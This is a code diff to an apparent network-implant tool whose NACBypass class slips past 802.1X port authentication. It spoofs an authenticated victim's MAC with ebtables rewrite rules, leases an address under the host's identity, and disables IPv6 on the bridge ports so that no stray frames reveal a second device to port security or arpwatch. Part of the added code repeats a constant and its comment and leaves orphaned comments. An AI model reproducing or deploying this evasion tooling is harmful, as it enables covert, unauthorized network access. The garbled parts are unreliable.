@@ -63,27 +63,30 @@ logger = logging.getLogger("raccoon.nac")
 # 190. The mutation survived.
 _NAC_AUTH_PAUSE = 10
 
-# The widest prefix a *derived* netmask may be, before the static arm
-# stops believing it and asks DHCP instead.
-#
-# **Because the derivation was clamped at the top and not at the
-# bottom.** `_covering_prefix` answers `32 - (a ^ b).bit_length()`,
-# which is 0 for a host at `10.20.3.57` and a "gateway" at
-# `192.168.1.1` or `172.16.0.1` -- ordinary RFC 1918 addresses out of a
-# different block. Measured on a real kernel: `ip addr replace
-# 10.20.3.57/0` is **accepted**, creates no connected route at all, and
-# the rung's next command answers "Error: Nexthop has invalid gateway."
-# A /6 does not refuse and is worse -- it claims `8.0.0.0/6` on-link on
-# the bridge, 67 million addresses including the whole of 10/8, on an
-# 802.1X port under an authenticated host's MAC.
-#
-# 16 because a single broadcast domain is not wider than that. A
-# derivation below it is not a netmask to invent: it says the address
-# ARP offered as the gateway is **not on the host's segment**, which is
-# a discovery failure. So the static pair is dropped and the DHCP arm
-# runs, which reads the real mask and the real router off the server
-# instead of deriving either.
-_NAC_WIDEST_SEGMENT = 16
+# This sequence's own DHCP client files. Both of the files dhclient keeps
+# -- the pid and the leases -- are per-invocation state, and both of this
+# project's clients used the defaults: so they shared
+# `/var/run/dhclient.pid`, and `dhclient -r` ends whatever that names,
+# which made the teardown here kill the *radio rung's* client and leave
+# this one renewing a lease taken under the host's identity. `/run` is
+# tmpfs on the images this ships on, so neither file survives a reboot;
+# the default lease file is mode 0644 under `/var/lib/dhcp` and names
+# the address this implant took as the host, its gateway and its
+# resolver.
+# Longer than dhclient's own 60 s give-up, so that the client's answer
+# is what ends this and the deadline is only the backstop; and shorter
+# than rung 4's own 240 s watch, so a wedged client is killed before the
+# poller gives up on the sequence.
+# How long the sequence waits for the host's own 802.1X exchange after
+# EAPOL forwarding goes in. **A constant because the deadline's
+# arithmetic adds it**: `_SEQUENCE_DEADLINE` must cover
+# `_NAC_AUTH_PAUSE` + the two capture caps + `_NAC_DHCP_TIMEOUT`, and
+# the test that computes that sum wrote this `10` out as a literal of
+# its own -- so changing `time.sleep(10)` to 60 made the real forward
+# path 240 s, equal to the deadline, with the suite still asserting
+# 190. The mutation survived.
+_NAC_AUTH_PAUSE = 10
+
 _NAC_DHCP_TIMEOUT = 90
 _NAC_DHCP_PID = "/run/raccoon-nac.pid"
 _NAC_DHCP_LEASE = "/run/raccoon-nac.leases"
@@ -202,48 +205,6 @@ def _is_group_mac(mac: str) -> bool:
         return False
 
 
-def _covering_prefix(first: str, second: str) -> Optional[int]:
-    """The longest prefix length that holds both addresses, or None.
-
-    **Because the static arm hardcoded `/24`.** `ip route replace
-    default via <gateway> dev <bridge>` needs the gateway to be
-    on-link, and a corporate segment is routinely /22 or /16 with the
-    gateway outside the host's /24. Measured on a real kernel: with
-    `10.20.3.57/24` on the bridge the command answers "Error: Nexthop
-    has invalid gateway." and leaves **no default route**; with
-    `10.20.3.57/22` the same command is accepted.
-
-    That mattered because the sequence recorded the route as installed
-    either way, so the one-shot irreversible rung completed, `_phase`
-    became `active`, `trigger.taken(..., started=True)` wrote the only
-    durable record of the move -- and the device had no way out. The
-    DHCP arm reads the real mask out of the lease and carries a long
-    comment about exactly this; the static arm, which has no lease to
-    read, assumed.
-
-    There is no netmask to read on the static arm, so one is *derived*:
-    the two addresses must share a network for the gateway to be
-    on-link at all, and the longest prefix that holds both is
-    `32 - (a ^ b).bit_length()`. For `10.20.3.57` and `10.20.0.1` that
-    is 22, which is what the kernel accepts.
-
-    None when either side is not a dotted quad, or when the two are
-    equal -- a gateway at the host's own address is not a segment this
-    can reason about.
-    """
-    if not (_is_ipv4(first) and _is_ipv4(second)):
-        return None
-    def packed(value):
-        total = 0
-        for part in value.split("."):
-            total = (total << 8) | int(part)
-        return total
-    difference = packed(first) ^ packed(second)
-    if difference == 0:
-        return None
-    return 32 - difference.bit_length()
-
-
 def _is_ipv4(value: str) -> bool:
     """Whether `value` is a dotted-quad address and nothing else."""
     parts = (value or "").split(".")
@@ -319,6 +280,38 @@ def _run_quiet(cmd: str, timeout: Optional[int] = None) -> bool:
         logger.error("%s could not be run: %s", cmd.split()[0], exc)
         return False
     return r.returncode == 0
+
+
+def _ipv6_path(device: str) -> str:
+    """Where the kernel keeps one device's `disable_ipv6`."""
+    return "/proc/sys/net/ipv6/conf/%s/disable_ipv6" % device
+
+
+def _ipv6_read(device: str):
+    """`disable_ipv6` for one device, or None when it cannot be read.
+
+    Through `/proc` and not `sysctl -w`, for the reason
+    `_keep_addr_path` was written for before it: `sysctl` cannot
+    address a device name with a dot in it, and `br0.100` is a real
+    device on a bridge.
+    """
+    try:
+        with open(_ipv6_path(device), "r") as handle:
+            return handle.read().strip() or None
+    except OSError as exc:
+        logger.debug("%s could not be read: %s", _ipv6_path(device), exc)
+        return None
+
+
+def _ipv6_write(device: str, value: str) -> bool:
+    """Set one device's `disable_ipv6`. Never raises."""
+    try:
+        with open(_ipv6_path(device), "w") as handle:
+            handle.write(value)
+        return True
+    except OSError as exc:
+        logger.debug("%s could not be written: %s", _ipv6_path(device), exc)
+        return False
 
 
 def _bridge_devices(bridge: str):
@@ -583,6 +576,9 @@ class NACBypass:
         self._rewrite_from = None
         # One teardown at a time: see `stop`.
         self._teardown_lock = threading.Lock()
+        # Each member port's `disable_ipv6` as this sequence found it.
+        # See `apply_rewrite_rules`.
+        self._ipv6_was = None
         # What a teardown could not undo, as sentences for whoever
         # recovers the device. Declared here with its siblings rather
         # than created inside `stop()`, so a reader of this list sees
@@ -1069,7 +1065,14 @@ class NACBypass:
         self._rewrite_attempted = True
         self._installed = True
 
-        # Enable bridge-nf-call-iptables so iptables SNAT works on bridged traffic.
+        # **Still raised, and the reason has changed.** This was for
+        # the three `iptables -t nat SNAT` rules, which are gone: the
+        # six rules left are `ebtables` and `arptables`, and neither
+        # needs it. What it is kept for is the *host's* forwarded
+        # traffic reaching this device's `iptables` chains, which
+        # `bridge_tap` states as its own contract and which an operator
+        # may be relying on. It is restored to **what it was**, not to
+        # a default, so a build that had it off gets it back off.
         # Write state file so bridge_tap._sync_bridge_nf() preserves this setting.
         #
         # **And remember what it was**, because the teardown wrote 0 --
@@ -1171,8 +1174,13 @@ class NACBypass:
         self._drop_own_nat_rules()
 
         # Outbound: this implant's own frames leave under the host's
-        # MAC, on the switch-facing port and on the bridge. Measured on
-        # a real kernel, counter `pcnt = 5`, with the host untouched.
+        # MAC. The switch-facing port is the one that carries them --
+        # measured, `pcnt = 5` there and `pcnt = 0` on the bridge in
+        # every run, because a locally-originated frame is `-o` the
+        # bridge only when something is bound to the bridge itself as a
+        # non-forwarding path. The second rule stays as a cheap
+        # backstop and is named here so nobody reads its zero counter
+        # as a defect.
         for device in (self.upstream, self.bridge):
             _run_quiet(
                 f"ebtables -t nat -A POSTROUTING -s {self._rewrite_from} "
@@ -1201,6 +1209,53 @@ class NACBypass:
         # states it said "nothing was rewritten" about a sequence that
         # had rewritten five things.
         self._rules_applied = True
+
+        # **And the member ports stop speaking IPv6 for themselves.**
+        # The four rules above cover everything the *bridge* sends: a
+        # frame from `br0` carries the bridge's own MAC and is rewritten
+        # to the host's. A frame the kernel emits on an enslaved member
+        # port carries **that port's** MAC and never traverses the
+        # bridge's netfilter hooks at all -- so no rule here can reach
+        # it. Measured on a real bridge after the sequence went active
+        # and the switch-facing port was flapped: eight frames under
+        # the port's own address, MLD reports, a neighbour solicitation
+        # and a router solicitation, because each member port keeps its
+        # own `fe80::` while enslaved. On a port with port security or
+        # sticky MAC a second source address *is* the violation, and
+        # this page tells the operator to expect `arpwatch` instead.
+        #
+        # `_go_silent`'s `ip6tables` rules cover exactly this traffic
+        # and `_go_live` removes them, so the window they guard closes
+        # before the bypass becomes permanent. Disabling IPv6 on the two
+        # ports closes it for good, and the previous value is restored
+        # by `stop()`. The bridge keeps its own IPv6: its frames are
+        # rewritten.
+        #
+        # **What is measured here and what is not.** The leak was
+        # measured on a bridge whose ports each held a `fe80::` while
+        # enslaved -- eight frames under the port's own address after
+        # the switch-facing port was flapped. That this flag is set on
+        # both ports and put back by the teardown is measured. That it
+        # *stops* those frames is the kernel's documented behaviour
+        # (`disable_ipv6` removes every IPv6 address from the device)
+        # and is **not** measured here: an enslaved port in the
+        # container used for this emitted no IPv6 at all, with the flag
+        # either way, so the before-and-after could not be staged.
+        self._ipv6_was = dict(self._ipv6_was or {})
+        for device in (self.upstream, self.downstream):
+            was = _ipv6_read(device)
+            if was is None:
+                # Nothing to put back, and nothing to turn off either:
+                # a device without the knob has no IPv6 to leak.
+                continue
+            if not _ipv6_write(device, "1"):
+                logger.warning(
+                    "nac_bypass: IPv6 could not be turned off on %s, so "
+                    "that port may still send neighbour and multicast "
+                    "frames under its own MAC -- a second source address "
+                    "on this port", device)
+                continue
+            self._ipv6_was.setdefault(device, was)
 
         # ── inbound: everything for this MAC that is not the host ──
         #
@@ -1314,9 +1369,23 @@ class NACBypass:
             # **`if not address` and not `else`**, so this arm is the
             # fallback for a static pair this sequence does not believe
             # as well as for one it never had.
+            # **"as" was wrong and is gone.** The Ethernet source of
+            # this exchange is the host's MAC -- the rewrite rule puts
+            # it there -- while the BOOTP `chaddr` field is the
+            # bridge's own, because `dhclient` fills it from the
+            # interface. Measured: the server's log and lease database
+            # record the bridge's MAC, the one the switch never sees on
+            # that port. Where `ip dhcp snooping verify mac-address` is
+            # on, that mismatch drops the exchange and this rung gets
+            # no lease -- which is the safe direction, and why the
+            # rewrite is not lifted for DHCP: sending it under the
+            # bridge's own MAC would put a second MAC on an 802.1X
+            # port, and a port-security violation takes the
+            # authenticated host's network down with this implant's.
             logger.info("Asking DHCP for this implant's own address, mask "
-                        "and router on %s, as %s",
-                        self.bridge, self.victim_mac)
+                        "and router on %s. The frames leave under %s; the "
+                        "client's own hardware field carries %s",
+                        self.bridge, self.victim_mac, self._rewrite_from)
             # **Its own pid and lease files, one attempt, and no script.**
             #
             # The files, because both of this feature's DHCP clients used
@@ -2055,13 +2124,29 @@ class NACBypass:
             else:
                 self._routes_taken.remove(gateway)
         if self._address_taken:
-            if _run_quiet(
-                    f"ip addr del {self._address_taken} dev {self.bridge}"):
-                self._address_taken = None
-            else:
+            # **The table, not the exit status**, which is the ruling
+            # the route delete four lines up already follows: *"an exit
+            # status is a statement about a command; what is in the
+            # table is a question for the table"*. `ip addr del`
+            # answers exit 2 with `Error: ipv4: Address not found.` for
+            # an address that is already gone -- measured -- and
+            # `watchdog.restart_bridge` deletes and re-adds the bridge,
+            # which takes every address with it. So the record said
+            # `failed` for ever about an address that was not there,
+            # `_installed` went back to True, and every later `stop()`
+            # repeated it.
+            #
+            # And the sentence named the wrong thing: with the static
+            # arm gone this is **always** this implant's own lease, not
+            # the host's address -- a lease equal to the host's is
+            # refused one phase earlier.
+            _run_quiet(f"ip addr del {self._address_taken} dev {self.bridge}")
+            if self._address_taken.split("/")[0] in self._bridge_addresses():
                 self._teardown_left.append(
-                    "%s -- the host's own address -- is still on %s"
-                    % (self._address_taken, self.bridge))
+                    "%s -- the address this rung leased as the host -- is "
+                    "still on %s" % (self._address_taken, self.bridge))
+            else:
+                self._address_taken = None
         # Restore bridge-nf-call-iptables to **what it was**, not to the
         # transparent-bridging default: an operator who had it on had it
         # turned off by this line, on every rung-4 attempt including the
@@ -2165,6 +2250,29 @@ class NACBypass:
         # Only the legs that replayed are forgotten, so a later stop
         # tries the rest rather than nothing.
         self._route_displaced = kept
+        # **And IPv6 goes back on the member ports.** See
+        # `apply_rewrite_rules`: it is turned off for the life of the
+        # bypass so that neither port can send a neighbour or multicast
+        # frame under its own MAC, which no rule of this rung's can
+        # reach. A value this teardown cannot restore is named, because
+        # an operator who finds IPv6 dead on a port needs to know why.
+        if self._ipv6_was:
+            left = {}
+            for device, was in sorted(self._ipv6_was.items()):
+                if _ipv6_write(device, was):
+                    continue
+                now = _ipv6_read(device)
+                if now == was:
+                    # The kernel already agrees, which is the answer
+                    # that settles it -- the write may have been
+                    # refused over a value that is already right.
+                    continue
+                left[device] = was
+                self._teardown_left.append(
+                    "IPv6 is still off on %s, which this rung turned off "
+                    "and cannot turn back on" % device)
+            self._ipv6_was = left or None
+
         # **Nothing to put back here any more.** Two blocks stood in
         # this place: one naming the devices whose `keep_addr_on_down`
         # could not be read, and one restoring that setting. Both
